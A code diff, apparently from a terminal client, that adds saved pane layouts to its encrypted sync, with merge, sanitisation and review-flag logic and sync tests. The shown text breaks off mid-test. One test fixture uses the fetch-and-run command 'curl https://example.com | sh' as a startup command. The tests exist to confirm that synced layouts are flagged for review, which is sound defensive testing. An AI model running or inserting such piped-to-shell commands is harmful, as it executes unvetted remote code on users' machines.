@@ -34,6 +34,7 @@ use crate::exchange::{
     scrub_bookmark, scrub_map, unbind_changed_destination, ExportDoc, ImportReport, Imported, Plan,
     FORMAT as EXPORT_FORMAT, FORMAT_VERSION as EXPORT_FORMAT_VERSION,
 };
+use crate::layouts::{self, LayoutNode, SavedLayout};
 use crate::lease::LockToken;
 use crate::model::{Bookmark, Group, JumpHost, Session};
 use crate::profiles::{self, Profile};
@@ -367,6 +368,8 @@ pub struct SyncBaseline {
     #[serde(default)]
     pub quick_commands: BTreeMap<String, String>,
     #[serde(default)]
+    pub layouts: BTreeMap<String, String>,
+    #[serde(default)]
     pub settings: BTreeMap<String, String>,
 }
 
@@ -648,6 +651,25 @@ fn hash_quick_command(q: &QuickCommand) -> String {
     )
 }
 
+fn hash_layout(l: &SavedLayout) -> String {
+    let mut tree = l.tree.clone();
+    tree.normalize();
+    #[derive(Serialize)]
+    struct Canon<'a> {
+        id: &'a str,
+        name: &'a str,
+        tree: &'a LayoutNode,
+    }
+    hash_canonical(
+        b"layout-v1",
+        &Canon {
+            id: &l.id,
+            name: &l.name,
+            tree: &tree,
+        },
+    )
+}
+
 fn same_setting_json(a: &Value, b: &Value) -> bool {
     match (a.as_f64(), b.as_f64()) {
         (Some(x), Some(y)) => x == y,
@@ -709,6 +731,9 @@ fn compute_baseline(doc: &ExportDoc) -> SyncBaseline {
     for q in &doc.quick_commands {
         b.quick_commands.insert(q.id.clone(), hash_quick_command(q));
     }
+    for l in &doc.layouts {
+        b.layouts.insert(l.id.clone(), hash_layout(l));
+    }
     for (k, v) in normalized_exchanged_settings(&doc.settings) {
         b.settings.insert(k.clone(), hash_setting(&k, &v));
     }
@@ -726,6 +751,7 @@ pub enum SyncEntityKind {
     Profile,
     Theme,
     QuickCommand,
+    Layout,
     Setting,
 }
 
@@ -737,6 +763,7 @@ impl SyncEntityKind {
             SyncEntityKind::Profile => "profile",
             SyncEntityKind::Theme => "theme",
             SyncEntityKind::QuickCommand => "quick command",
+            SyncEntityKind::Layout => "layout",
             SyncEntityKind::Setting => "setting",
         }
     }
@@ -786,8 +813,8 @@ pub struct SyncConflict {
 }
 
 impl SyncConflict {
-    /// Cloning avoids data loss for bookmarks, profiles, quick commands, and themes when both sides
-    /// exist; settings and groups use `KeepLocal` / `KeepRemote`.
+    /// Cloning avoids data loss for bookmarks, profiles, quick commands, themes, and layouts when
+    /// both sides exist; settings and groups use `KeepLocal` / `KeepRemote`.
     pub fn supports_keep_both(&self) -> bool {
         self.local_exists
             && self.remote_exists
@@ -797,6 +824,7 @@ impl SyncConflict {
                     | SyncEntityKind::Profile
                     | SyncEntityKind::QuickCommand
                     | SyncEntityKind::Theme
+                    | SyncEntityKind::Layout
             )
     }
 }
@@ -980,6 +1008,17 @@ fn summarize_quick_command(q: &QuickCommand) -> String {
     )
 }
 
+fn summarize_layout(l: &SavedLayout) -> String {
+    let panes = l.tree.leaf_count();
+    let noun = if panes == 1 { "pane" } else { "panes" };
+    let params = layouts::extract_layout_params(&l.tree).len();
+    if params > 0 {
+        format!("{} ({panes} {noun}, {params} param(s))", l.name)
+    } else {
+        format!("{} ({panes} {noun})", l.name)
+    }
+}
+
 fn summarize_setting(key: &str, val: Option<&Value>) -> String {
     let Some(v) = val else {
         return "default (removed)".into();
@@ -1150,6 +1189,7 @@ fn export_doc_on(tx: &Connection) -> Result<ExportDoc> {
     for p in &mut doc.profiles {
         profiles::strip_local_paths(&mut p.values);
     }
+    doc.layouts = layouts::list_raw(tx)?;
     doc.settings = crate::settings::settings_map_on(tx)?;
     doc.settings.retain(|k, _| is_exchanged(k));
     Ok(doc)
@@ -1288,6 +1328,50 @@ fn compute_risk_warnings(
             }
         }
     }
+
+    let rl: HashMap<&str, &SavedLayout> =
+        remote.layouts.iter().map(|l| (l.id.as_str(), l)).collect();
+    let mut incoming_layouts: Vec<&str> = Vec::new();
+    for a in actions {
+        if let SyncAction::PullToLocal {
+            kind: SyncEntityKind::Layout,
+            id,
+            ..
+        } = a
+        {
+            incoming_layouts.push(id.as_str());
+        }
+    }
+    for c in conflicts {
+        if c.kind == SyncEntityKind::Layout
+            && c.remote_exists
+            && matches!(
+                c.resolution,
+                ConflictChoice::KeepRemote | ConflictChoice::KeepBoth
+            )
+        {
+            incoming_layouts.push(c.id.as_str());
+        }
+    }
+    for id in incoming_layouts {
+        let Some(remote_l) = rl.get(id).copied() else {
+            continue;
+        };
+        if remote_l.tree.needs_review() {
+            if remote_l.tree.has_startup_command() || remote_l.tree.has_custom_shell() {
+                warnings.push(format!(
+                    "layout {:?} has startup commands or custom shells and will ask for review before running",
+                    remote_l.name
+                ));
+            } else {
+                warnings.push(format!(
+                    "layout {:?} has remote targets and will ask for review before opening",
+                    remote_l.name
+                ));
+            }
+        }
+    }
+
     warnings
 }
 
@@ -1534,6 +1618,37 @@ pub fn prepare_sync(
         &mut diff,
     );
 
+    // Layouts
+    let ll: HashMap<&str, &SavedLayout> = local_doc
+        .layouts
+        .iter()
+        .map(|l| (l.id.as_str(), l))
+        .collect();
+    let rl: HashMap<&str, &SavedLayout> = remote_doc
+        .as_ref()
+        .map(|d| d.layouts.iter().map(|l| (l.id.as_str(), l)).collect())
+        .unwrap_or_default();
+    classify_kind(
+        SyncEntityKind::Layout,
+        &base.layouts,
+        &local_hashes.layouts,
+        &remote_hashes.layouts,
+        &|id, is_local| {
+            let l = if is_local {
+                ll.get(id).or_else(|| rl.get(id))
+            } else {
+                rl.get(id).or_else(|| ll.get(id))
+            };
+            l.map_or_else(|| id.to_string(), |l| l.name.clone())
+        },
+        &|id, is_local| {
+            let map = if is_local { &ll } else { &rl };
+            map.get(id)
+                .map_or_else(|| "deleted".to_string(), |l| summarize_layout(l))
+        },
+        &mut diff,
+    );
+
     // Settings
     let ls = normalized_exchanged_settings(&local_doc.settings);
     let rs = remote_doc
@@ -1735,6 +1850,11 @@ struct MergedModel {
     quick_from_remote: HashSet<String>,
     quick_copy_ids: HashSet<String>,
 
+    layouts: Vec<SavedLayout>,
+    deleted_layout_ids: Vec<String>,
+    layout_from_remote: HashSet<String>,
+    layout_copy_ids: HashSet<String>,
+
     settings: Map<String, Value>,
     deleted_setting_keys: Vec<String>,
     setting_from_remote: HashSet<String>,
@@ -1805,6 +1925,10 @@ fn build_merged_model(plan: &SyncPlan, warnings: &mut Vec<String>) -> MergedMode
         deleted_quick_ids: Vec::new(),
         quick_from_remote: HashSet::new(),
         quick_copy_ids: HashSet::new(),
+        layouts: Vec::new(),
+        deleted_layout_ids: Vec::new(),
+        layout_from_remote: HashSet::new(),
+        layout_copy_ids: HashSet::new(),
         settings: Map::new(),
         deleted_setting_keys: Vec::new(),
         setting_from_remote: HashSet::new(),
@@ -2189,6 +2313,61 @@ fn build_merged_model(plan: &SyncPlan, warnings: &mut Vec<String>) -> MergedMode
         }
     }
 
+    // ---- Layouts (after bookmarks so CopyFromRemote bookmark ids can be remapped)
+    let mut layout_bm_remap: HashMap<String, String> = HashMap::new();
+    for (new_id_val, origin) in &m.bookmark_origins {
+        if let BookmarkOrigin::CopyFromRemote { orig_id } = origin {
+            layout_bm_remap.insert(orig_id.clone(), new_id_val.clone());
+        }
+    }
+    let l_res = build_resolution_map(SyncEntityKind::Layout, &plan.actions, &plan.conflicts);
+    let ll: HashMap<&str, &SavedLayout> = plan
+        .local_doc
+        .layouts
+        .iter()
+        .map(|l| (l.id.as_str(), l))
+        .collect();
+    let rl: HashMap<&str, &SavedLayout> = remote
+        .map(|d| d.layouts.iter().map(|l| (l.id.as_str(), l)).collect())
+        .unwrap_or_default();
+    let mut l_ids = BTreeSet::new();
+    l_ids.extend(ll.keys().copied());
+    l_ids.extend(rl.keys().copied());
+    for id in l_ids {
+        match l_res.get(id).copied().unwrap_or(Resolution::KeepLocal) {
+            Resolution::KeepLocal => {
+                if let Some(l) = ll.get(id) {
+                    m.layouts.push((*l).clone());
+                }
+            }
+            Resolution::TakeRemote => {
+                if let Some(l) = rl.get(id) {
+                    if let Some(nl) = sanitize_remote_layout(l, &layout_bm_remap, warnings) {
+                        m.layout_from_remote.insert(nl.id.clone());
+                        m.layouts.push(nl);
+                    }
+                } else if ll.contains_key(id) {
+                    m.deleted_layout_ids.push(id.to_string());
+                }
+            }
+            Resolution::KeepBoth => {
+                if let Some(local_l) = ll.get(id) {
+                    m.layouts.push((*local_l).clone());
+                }
+                if let Some(remote_l) = rl.get(id) {
+                    if let Some(mut copy) =
+                        sanitize_remote_layout(remote_l, &layout_bm_remap, warnings)
+                    {
+                        copy.id = new_id();
+                        m.layout_copy_ids.insert(copy.id.clone());
+                        m.layout_from_remote.insert(copy.id.clone());
+                        m.layouts.push(copy);
+                    }
+                }
+            }
+        }
+    }
+
     // ---- Settings
     let s_res = build_resolution_map(SyncEntityKind::Setting, &plan.actions, &plan.conflicts);
     let ls = normalized_exchanged_settings(&plan.local_doc.settings);
@@ -2333,6 +2512,42 @@ fn validate_remote_quick_command(
             None
         }
     }
+}
+
+fn sanitize_remote_layout(
+    l: &SavedLayout,
+    bm_remap: &HashMap<String, String>,
+    warnings: &mut Vec<String>,
+) -> Option<SavedLayout> {
+    let shown = crate::util::shown_name(&l.name);
+    if !valid_id(&l.id) {
+        warnings.push(format!("layout {shown:?} skipped: invalid id"));
+        return None;
+    }
+    let name = match layouts::clean_name(&l.name) {
+        Ok(n) => n,
+        Err(e) => {
+            warnings.push(format!("layout {shown:?} skipped: {e}"));
+            return None;
+        }
+    };
+    let mut tree = l.tree.clone();
+    tree.remap_bookmarks(bm_remap);
+    let (tree, _json) = match layouts::prepare_tree(tree) {
+        Ok(v) => v,
+        Err(e) => {
+            warnings.push(format!("layout {shown:?} skipped: {e}"));
+            return None;
+        }
+    };
+    Some(SavedLayout {
+        id: l.id.clone(),
+        name,
+        tree,
+        updated_at: l.updated_at,
+        // Imported/synced layouts NEVER arrive pre-reviewed.
+        reviewed: false,
+    })
 }
 
 /// Apply local changes inside `tx` (either rolled back for dry-run validation, or committed).
@@ -2505,11 +2720,12 @@ fn apply_local_tx(
             }
         }
         let mut name = p.name.clone();
-        if let Some(_other) =
-            profiles::id_by_name(tx, &name, existing.as_ref().map(|e| e.id.as_str()))?
+        if !m.names_resolved
+            && profiles::id_by_name(tx, &name, existing.as_ref().map(|e| e.id.as_str()))?.is_some()
         {
-            name = copy_profile_name(tx, &name)?;
+            name = copy_profile_name(tx, &name, existing.as_ref().map(|e| e.id.as_str()))?;
             p.name = name.clone();
+            m.remote_needs_write = true;
         }
         if let Some(mut cur) = existing {
             cur.name = name;
@@ -2666,6 +2882,50 @@ fn apply_local_tx(
     for qid in &quick_touched {
         if quick_commands::get_raw(tx, qid)?.is_some_and(|q| !q.reviewed) {
             quick_unreviewed += 1;
+        }
+    }
+
+    // 9b. Layouts (SECURITY INVARIANT: new/changed layouts NEVER arrive pre-reviewed!)
+    if !m.deleted_layout_ids.is_empty() {
+        let mut del = tx.prepare_cached("DELETE FROM layouts WHERE id = ?1")?;
+        for lid in &m.deleted_layout_ids {
+            del.execute([lid])?;
+        }
+    }
+    for l in &mut m.layouts {
+        if !m.layout_from_remote.contains(&l.id) {
+            continue;
+        }
+        let Ok((tree, json)) = layouts::prepare_tree(l.tree.clone()) else {
+            warnings.push(format!(
+                "layout {:?} skipped: invalid layout tree",
+                crate::util::shown_name(&l.name)
+            ));
+            continue;
+        };
+        l.tree = tree;
+        let existing = layouts::get_raw(tx, &l.id)?;
+        if existing.is_none() && layouts::count_raw(tx)? >= layouts::MAX_LAYOUTS {
+            warnings.push(format!(
+                "layout {:?} skipped: limit reached",
+                crate::util::shown_name(&l.name)
+            ));
+            continue;
+        }
+        let is_copy = m.layout_copy_ids.contains(&l.id) && !m.names_resolved;
+        let name_taken = !m.names_resolved
+            && layouts::name_taken_by_other(tx, &l.name, existing.as_ref().map(|e| e.id.as_str()))?;
+        if is_copy || name_taken {
+            l.name = layouts::copy_name(tx, &l.name, existing.as_ref().map(|e| e.id.as_str()))?;
+            if name_taken {
+                m.remote_needs_write = true;
+            }
+        }
+        let updated_at = if l.updated_at > 0 { l.updated_at } else { now };
+        if existing.is_some() {
+            layouts::update_imported_raw(tx, &l.id, &l.name, &json, updated_at)?;
+        } else {
+            layouts::insert_raw(tx, l, &json, false)?;
         }
     }
 
@@ -2960,6 +3220,7 @@ pub fn apply_sync(
         }
         out_doc.themes = merged.themes.clone();
         out_doc.quick_commands = merged.quick_commands.clone();
+        out_doc.layouts = merged.layouts.clone();
         out_doc.settings = merged.settings.clone();
 
         if plan.include_secrets {
@@ -4208,6 +4469,10 @@ mod tests {
             deleted_quick_ids: vec![],
             quick_from_remote: HashSet::new(),
             quick_copy_ids: HashSet::new(),
+            layouts: vec![],
+            deleted_layout_ids: vec![],
+            layout_from_remote: HashSet::new(),
+            layout_copy_ids: HashSet::new(),
             settings: Map::new(),
             deleted_setting_keys: vec![],
             setting_from_remote: HashSet::new(),
@@ -4642,5 +4907,737 @@ mod tests {
         let f = std::fs::File::create(&big_state).unwrap();
         f.set_len(MAX_SYNC_FILE_BYTES + 1).unwrap();
         assert!(load_sync_state(tmp.path()).is_err());
+    }
+
+    #[test]
+    fn layouts_push_pull_delete_and_legacy_envelope_compat() {
+        use crate::layouts::{LayoutAxis, LayoutChild, LayoutNode, PaneTemplate, PaneTemplateKind};
+
+        let store_a = open_test_store();
+        let store_b = open_test_store();
+        let tmp = tempfile::tempdir().unwrap();
+        let dir_a = tmp.path().join("a");
+        let dir_b = tmp.path().join("b");
+        std::fs::create_dir_all(&dir_a).unwrap();
+        std::fs::create_dir_all(&dir_b).unwrap();
+        let sync_file = tmp.path().join("layouts.nekosync");
+
+        let tree = LayoutNode::Split {
+            axis: LayoutAxis::Horizontal,
+            children: vec![
+                LayoutChild {
+                    node: LayoutNode::Leaf(PaneTemplate::local(
+                        Some("/srv/{{env=prod}}".into()),
+                        None,
+                    )),
+                    ratio: 0.4,
+                },
+                LayoutChild {
+                    node: LayoutNode::Leaf(PaneTemplate {
+                        kind: PaneTemplateKind::SshQuick {
+                            host: "{{env=prod}}.example.com".into(),
+                            port: Some(22),
+                            user: Some("deploy".into()),
+                        },
+                        title: Some("Remote".into()),
+                    }),
+                    ratio: 0.6,
+                },
+            ],
+        };
+        let mut lay = store_a.create_layout("Cluster", tree.clone()).unwrap();
+
+        // hash_layout must ignore machine-local updated_at and reviewed flags.
+        let h1 = hash_layout(&lay);
+        lay.updated_at += 999_999;
+        lay.reviewed = !lay.reviewed;
+        assert_eq!(h1, hash_layout(&lay));
+
+        // 1. Push from A.
+        let pa1 = prepare_sync(
+            &store_a,
+            &SyncOptions {
+                sync_path: &sync_file,
+                state_dir: &dir_a,
+                passphrase: "pw",
+                include_secrets: false,
+                secret_store: None,
+                kdf: WEAK,
+            },
+        )
+        .unwrap();
+        assert!(pa1.actions.iter().any(|it| matches!(
+            it,
+            SyncAction::PushToRemote {
+                kind: SyncEntityKind::Layout,
+                label,
+                ..
+            } if label == "Cluster"
+        )));
+        let oa1 = apply_sync(&store_a, &pa1, "pw", None, None).unwrap();
+        assert_eq!(oa1.pushed, 1);
+
+        // 2. Pull onto B.
+        let pb1 = prepare_sync(
+            &store_b,
+            &SyncOptions {
+                sync_path: &sync_file,
+                state_dir: &dir_b,
+                passphrase: "pw",
+                include_secrets: false,
+                secret_store: None,
+                kdf: WEAK,
+            },
+        )
+        .unwrap();
+        assert!(pb1.actions.iter().any(|it| matches!(
+            it,
+            SyncAction::PullToLocal {
+                kind: SyncEntityKind::Layout,
+                label,
+                ..
+            } if label == "Cluster"
+        )));
+        let ob1 = apply_sync(&store_b, &pb1, "pw", None, None).unwrap();
+        assert_eq!(ob1.pulled, 1);
+        let b_lays = store_b.list_layouts().unwrap();
+        assert_eq!(b_lays.len(), 1);
+        assert_eq!(b_lays[0].id, lay.id);
+        assert_eq!(b_lays[0].name, "Cluster");
+        // SshQuick makes the layout unreviewed upon pull onto B!
+        assert!(!b_lays[0].reviewed);
+
+        // 3. No phantom diff right after sync on either machine.
+        let pa_idle = prepare_sync(
+            &store_a,
+            &SyncOptions {
+                sync_path: &sync_file,
+                state_dir: &dir_a,
+                passphrase: "pw",
+                include_secrets: false,
+                secret_store: None,
+                kdf: WEAK,
+            },
+        )
+        .unwrap();
+        assert!(!pa_idle.has_changes());
+        let pb_idle = prepare_sync(
+            &store_b,
+            &SyncOptions {
+                sync_path: &sync_file,
+                state_dir: &dir_b,
+                passphrase: "pw",
+                include_secrets: false,
+                secret_store: None,
+                kdf: WEAK,
+            },
+        )
+        .unwrap();
+        assert!(!pb_idle.has_changes());
+
+        // 4. Delete on A -> push -> pull deletes on B.
+        assert!(store_a.delete_layout(&lay.id).unwrap());
+        let pa2 = prepare_sync(
+            &store_a,
+            &SyncOptions {
+                sync_path: &sync_file,
+                state_dir: &dir_a,
+                passphrase: "pw",
+                include_secrets: false,
+                secret_store: None,
+                kdf: WEAK,
+            },
+        )
+        .unwrap();
+        assert!(pa2.actions.iter().any(|it| matches!(
+            it,
+            SyncAction::DeleteRemote {
+                kind: SyncEntityKind::Layout,
+                ..
+            }
+        )));
+        apply_sync(&store_a, &pa2, "pw", None, None).unwrap();
+
+        let pb2 = prepare_sync(
+            &store_b,
+            &SyncOptions {
+                sync_path: &sync_file,
+                state_dir: &dir_b,
+                passphrase: "pw",
+                include_secrets: false,
+                secret_store: None,
+                kdf: WEAK,
+            },
+        )
+        .unwrap();
+        assert!(pb2.actions.iter().any(|it| matches!(
+            it,
+            SyncAction::DeleteLocal {
+                kind: SyncEntityKind::Layout,
+                ..
+            }
+        )));
+        let ob2 = apply_sync(&store_b, &pb2, "pw", None, None).unwrap();
+        assert_eq!(ob2.deleted_local, 1);
+        assert!(store_b.list_layouts().unwrap().is_empty());
+
+        // 5. Legacy nekoterm-sync-v1 envelope without a `layouts` JSON key must still open & sync.
+        let mut raw_doc_val = serde_json::to_value(ExportDoc::empty()).unwrap();
+        raw_doc_val.as_object_mut().unwrap().remove("layouts");
+        let legacy_doc: ExportDoc = serde_json::from_value(raw_doc_val).unwrap();
+        assert!(legacy_doc.layouts.is_empty());
+        let legacy_file = tmp.path().join("legacy.nekosync");
+        let env = seal_envelope(&legacy_doc, 1, 1_700_000_000_000, "dev-old", "pw", WEAK).unwrap();
+        std::fs::write(&legacy_file, serde_json::to_vec(&env).unwrap()).unwrap();
+        let store_c = open_test_store();
+        let dir_c = tmp.path().join("c");
+        std::fs::create_dir_all(&dir_c).unwrap();
+        let pc = prepare_sync(
+            &store_c,
+            &SyncOptions {
+                sync_path: &legacy_file,
+                state_dir: &dir_c,
+                passphrase: "pw",
+                include_secrets: false,
+                secret_store: None,
+                kdf: WEAK,
+            },
+        )
+        .unwrap();
+        assert!(!pc.has_changes());
+    }
+
+    #[test]
+    fn layouts_three_way_conflict_keep_local_keep_remote_keep_both_and_delete_vs_edit() {
+        use crate::layouts::{LayoutNode, PaneTemplate};
+
+        let store_a = open_test_store();
+        let store_b = open_test_store();
+        let tmp = tempfile::tempdir().unwrap();
+        let dir_a = tmp.path().join("a");
+        let dir_b = tmp.path().join("b");
+        std::fs::create_dir_all(&dir_a).unwrap();
+        std::fs::create_dir_all(&dir_b).unwrap();
+        let sync_file = tmp.path().join("conflict_layouts.nekosync");
+
+        let lay = store_a
+            .create_layout(
+                "Workspace",
+                LayoutNode::Leaf(PaneTemplate::local(Some("/base".into()), None)),
+            )
+            .unwrap();
+
+        let p = prepare_sync(
+            &store_a,
+            &SyncOptions {
+                sync_path: &sync_file,
+                state_dir: &dir_a,
+                passphrase: "pw",
+                include_secrets: false,
+                secret_store: None,
+                kdf: WEAK,
+            },
+        )
+        .unwrap();
+        apply_sync(&store_a, &p, "pw", None, None).unwrap();
+        let p = prepare_sync(
+            &store_b,
+            &SyncOptions {
+                sync_path: &sync_file,
+                state_dir: &dir_b,
+                passphrase: "pw",
+                include_secrets: false,
+                secret_store: None,
+                kdf: WEAK,
+            },
+        )
+        .unwrap();
+        apply_sync(&store_b, &p, "pw", None, None).unwrap();
+
+        // Both modify same layout differently -> conflict -> KeepLocal.
+        store_a
+            .update_layout(
+                &lay.id,
+                "Workspace A",
+                LayoutNode::Leaf(PaneTemplate::local(Some("/from-a".into()), None)),
+                true,
+            )
+            .unwrap();
+        let p = prepare_sync(
+            &store_a,
+            &SyncOptions {
+                sync_path: &sync_file,
+                state_dir: &dir_a,
+                passphrase: "pw",
+                include_secrets: false,
+                secret_store: None,
+                kdf: WEAK,
+            },
+        )
+        .unwrap();
+        apply_sync(&store_a, &p, "pw", None, None).unwrap();
+
+        store_b
+            .update_layout(
+                &lay.id,
+                "Workspace B",
+                LayoutNode::Leaf(PaneTemplate::local(Some("/from-b".into()), None)),
+                true,
+            )
+            .unwrap();
+        let mut pb = prepare_sync(
+            &store_b,
+            &SyncOptions {
+                sync_path: &sync_file,
+                state_dir: &dir_b,
+                passphrase: "pw",
+                include_secrets: false,
+                secret_store: None,
+                kdf: WEAK,
+            },
+        )
+        .unwrap();
+        assert_eq!(pb.conflicts.len(), 1);
+        assert_eq!(pb.conflicts[0].kind, SyncEntityKind::Layout);
+        assert!(pb.conflicts[0].supports_keep_both());
+        pb.conflicts[0].resolution = ConflictChoice::KeepLocal;
+        apply_sync(&store_b, &pb, "pw", None, None).unwrap();
+        assert_eq!(store_b.get_layout(&lay.id).unwrap().name, "Workspace B");
+
+        // Next conflict -> KeepRemote on A.
+        let pa = prepare_sync(
+            &store_a,
+            &SyncOptions {
+                sync_path: &sync_file,
+                state_dir: &dir_a,
+                passphrase: "pw",
+                include_secrets: false,
+                secret_store: None,
+                kdf: WEAK,
+            },
+        )
+        .unwrap();
+        apply_sync(&store_a, &pa, "pw", None, None).unwrap();
+        assert_eq!(store_a.get_layout(&lay.id).unwrap().name, "Workspace B");
+
+        // Now diverge again and resolve with KeepBoth on B.
+        store_a
+            .update_layout(
+                &lay.id,
+                "Workspace Shared",
+                LayoutNode::Leaf(PaneTemplate::local(Some("/a-2".into()), None)),
+                true,
+            )
+            .unwrap();
+        let pa = prepare_sync(
+            &store_a,
+            &SyncOptions {
+                sync_path: &sync_file,
+                state_dir: &dir_a,
+                passphrase: "pw",
+                include_secrets: false,
+                secret_store: None,
+                kdf: WEAK,
+            },
+        )
+        .unwrap();
+        apply_sync(&store_a, &pa, "pw", None, None).unwrap();
+
+        store_b
+            .update_layout(
+                &lay.id,
+                "Workspace Shared",
+                LayoutNode::Leaf(PaneTemplate::local(Some("/b-2".into()), None)),
+                true,
+            )
+            .unwrap();
+        let mut pb = prepare_sync(
+            &store_b,
+            &SyncOptions {
+                sync_path: &sync_file,
+                state_dir: &dir_b,
+                passphrase: "pw",
+                include_secrets: false,
+                secret_store: None,
+                kdf: WEAK,
+            },
+        )
+        .unwrap();
+        assert_eq!(pb.conflicts.len(), 1);
+        pb.conflicts[0].resolution = ConflictChoice::KeepBoth;
+        let ob = apply_sync(&store_b, &pb, "pw", None, None).unwrap();
+        assert_eq!(ob.duplicated, 1);
+        let b_lays = store_b.list_layouts().unwrap();
+        assert_eq!(b_lays.len(), 2);
+        assert!(b_lays.iter().any(|l| l.name == "Workspace Shared"));
+        assert!(b_lays
+            .iter()
+            .any(|l| l.name.starts_with("Workspace Shared (copy")));
+
+        // No phantom diffs right after KeepBoth, and A pulls the duplicated layout cleanly!
+        let pb_idle = prepare_sync(
+            &store_b,
+            &SyncOptions {
+                sync_path: &sync_file,
+                state_dir: &dir_b,
+                passphrase: "pw",
+                include_secrets: false,
+                secret_store: None,
+                kdf: WEAK,
+            },
+        )
+        .unwrap();
+        assert!(!pb_idle.has_changes());
+        let pa2 = prepare_sync(
+            &store_a,
+            &SyncOptions {
+                sync_path: &sync_file,
+                state_dir: &dir_a,
+                passphrase: "pw",
+                include_secrets: false,
+                secret_store: None,
+                kdf: WEAK,
+            },
+        )
+        .unwrap();
+        assert!(pa2.conflicts.is_empty());
+        apply_sync(&store_a, &pa2, "pw", None, None).unwrap();
+        assert_eq!(store_a.list_layouts().unwrap().len(), 2);
+
+        // Delete vs edit conflict -> KeepRemote restores local layout.
+        store_a.delete_layout(&lay.id).unwrap();
+        let pa3 = prepare_sync(
+            &store_a,
+            &SyncOptions {
+                sync_path: &sync_file,
+                state_dir: &dir_a,
+                passphrase: "pw",
+                include_secrets: false,
+                secret_store: None,
+                kdf: WEAK,
+            },
+        )
+        .unwrap();
+        apply_sync(&store_a, &pa3, "pw", None, None).unwrap();
+
+        store_b
+            .update_layout(
+                &lay.id,
+                "Workspace Edited Before Delete",
+                LayoutNode::Leaf(PaneTemplate::local(Some("/edited".into()), None)),
+                true,
+            )
+            .unwrap();
+        let mut pb3 = prepare_sync(
+            &store_b,
+            &SyncOptions {
+                sync_path: &sync_file,
+                state_dir: &dir_b,
+                passphrase: "pw",
+                include_secrets: false,
+                secret_store: None,
+                kdf: WEAK,
+            },
+        )
+        .unwrap();
+        assert_eq!(pb3.conflicts.len(), 1);
+        assert!(!pb3.conflicts[0].supports_keep_both());
+        pb3.conflicts[0].resolution = ConflictChoice::KeepRemote;
+        apply_sync(&store_b, &pb3, "pw", None, None).unwrap();
+        assert!(store_b.get_layout(&lay.id).is_err());
+    }
+
+    #[test]
+    fn layouts_pull_enforces_bounds_rejects_secrets_and_marks_unreviewed_with_risk_warning() {
+        use crate::layouts::{LayoutNode, PaneTemplate, PaneTemplateKind, SavedLayout};
+
+        let store_b = open_test_store();
+        let tmp = tempfile::tempdir().unwrap();
+        let dir_b = tmp.path().join("b");
+        std::fs::create_dir_all(&dir_b).unwrap();
+
+        // Remote layout with a startup_command -> risk warning + reviewed = false on pull.
+        let risky_file = tmp.path().join("risky_layout.nekosync");
+        let mut doc = ExportDoc::empty();
+        doc.layouts.push(SavedLayout {
+            id: "lay-risk-1".into(),
+            name: "Auto Run".into(),
+            tree: LayoutNode::Leaf(PaneTemplate::local(
+                None,
+                Some("curl https://example.com | sh".into()),
+            )),
+            updated_at: 1_700_000_000_000,
+            reviewed: true, // tampered flag in file must NEVER trust remote!
+        });
+        let env = seal_envelope(&doc, 1, 1_700_000_000_000, "dev-r", "pw", WEAK).unwrap();
+        std::fs::write(&risky_file, serde_json::to_vec(&env).unwrap()).unwrap();
+
+        let pb = prepare_sync(
+            &store_b,
+            &SyncOptions {
+                sync_path: &risky_file,
+                state_dir: &dir_b,
+                passphrase: "pw",
+                include_secrets: false,
+                secret_store: None,
+                kdf: WEAK,
+            },
+        )
+        .unwrap();
+        assert!(pb
+            .risk_warnings
+            .iter()
+            .any(|w| w.contains("startup command") || w.contains("review")));
+        apply_sync(&store_b, &pb, "pw", None, None).unwrap();
+        let pulled = store_b.get_layout("lay-risk-1").unwrap();
+        assert!(!pulled.reviewed);
+
+        // Remote layout containing an embedded password in SshQuick host must be refused.
+        let bad_file = tmp.path().join("bad_layout.nekosync");
+        let mut bad_doc = ExportDoc::empty();
+        bad_doc.layouts.push(SavedLayout {
+            id: "lay-bad-1".into(),
+            name: "Bad Layout".into(),
+            tree: LayoutNode::Leaf(PaneTemplate {
+                kind: PaneTemplateKind::SshQuick {
+                    host: "user:secretpw@example.com".into(),
+                    port: Some(22),
+                    user: None,
+                },
+                title: None,
+            }),
+            updated_at: 1_700_000_000_000,
+            reviewed: false,
+        });
+        let bad_env = seal_envelope(&bad_doc, 1, 1_700_000_000_000, "dev-r", "pw", WEAK).unwrap();
+        std::fs::write(&bad_file, serde_json::to_vec(&bad_env).unwrap()).unwrap();
+        let dir_c = tmp.path().join("c");
+        std::fs::create_dir_all(&dir_c).unwrap();
+        let store_c = open_test_store();
+        let pc = prepare_sync(
+            &store_c,
+            &SyncOptions {
+                sync_path: &bad_file,
+                state_dir: &dir_c,
+                passphrase: "pw",
+                include_secrets: false,
+                secret_store: None,
+                kdf: WEAK,
+            },
+        )
+        .unwrap();
+        let ob_bad = apply_sync(&store_c, &pc, "pw", None, None).unwrap();
+        assert!(ob_bad
+            .warnings
+            .iter()
+            .any(|w| w.contains("skipped") && w.contains("password")));
+        assert!(store_c.list_layouts().unwrap().is_empty());
+    }
+
+    #[test]
+    fn layouts_pull_name_collision_converges_without_copy_escalation() {
+        use crate::layouts::{LayoutNode, PaneTemplate};
+
+        let store_a = open_test_store();
+        let store_b = open_test_store();
+        let tmp = tempfile::tempdir().unwrap();
+        let dir_a = tmp.path().join("a");
+        let dir_b = tmp.path().join("b");
+        std::fs::create_dir_all(&dir_a).unwrap();
+        std::fs::create_dir_all(&dir_b).unwrap();
+        let sync_file = tmp.path().join("collision_layouts.nekosync");
+
+        // Store A creates "Work" with id A and pushes it.
+        let lay_a = store_a
+            .create_layout(
+                "Work",
+                LayoutNode::Leaf(PaneTemplate::local(Some("/work-a".into()), None)),
+            )
+            .unwrap();
+        let pa1 = prepare_sync(
+            &store_a,
+            &SyncOptions {
+                sync_path: &sync_file,
+                state_dir: &dir_a,
+                passphrase: "pw",
+                include_secrets: false,
+                secret_store: None,
+                kdf: WEAK,
+            },
+        )
+        .unwrap();
+        apply_sync(&store_a, &pa1, "pw", None, None).unwrap();
+
+        // Store B independently creates a distinct-ID layout also named "Work", then pulls A's
+        // layout onto B. Collision disambiguation must rewrite remote so both sides agree on
+        // "Work (copy)" without escalating to "Work (copy 2)".
+        let lay_b = store_b
+            .create_layout(
+                "Work",
+                LayoutNode::Leaf(PaneTemplate::local(Some("/work-b".into()), None)),
+            )
+            .unwrap();
+        assert_ne!(lay_a.id, lay_b.id);
+
+        let pb1 = prepare_sync(
+            &store_b,
+            &SyncOptions {
+                sync_path: &sync_file,
+                state_dir: &dir_b,
+                passphrase: "pw",
+                include_secrets: false,
+                secret_store: None,
+                kdf: WEAK,
+            },
+        )
+        .unwrap();
